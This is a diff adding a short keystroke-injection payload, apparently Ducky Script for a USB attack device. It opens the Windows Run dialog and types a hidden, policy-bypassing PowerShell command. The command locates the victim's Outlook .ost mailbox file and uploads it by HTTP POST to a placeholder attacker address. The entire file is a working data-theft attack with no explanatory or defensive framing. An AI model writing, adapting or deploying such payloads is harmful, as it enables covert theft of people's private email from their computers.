@@ -1,0 +1,8 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Get-ChildItem "$env:LOCALAPPDATA\Microsoft\Outlook"
+STRING  -Filter *.ost -EA 0|Where Length -lt 300MB|Select -First 1|ForEach{$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$_.FullName)|Out-Null}"
+ENTER
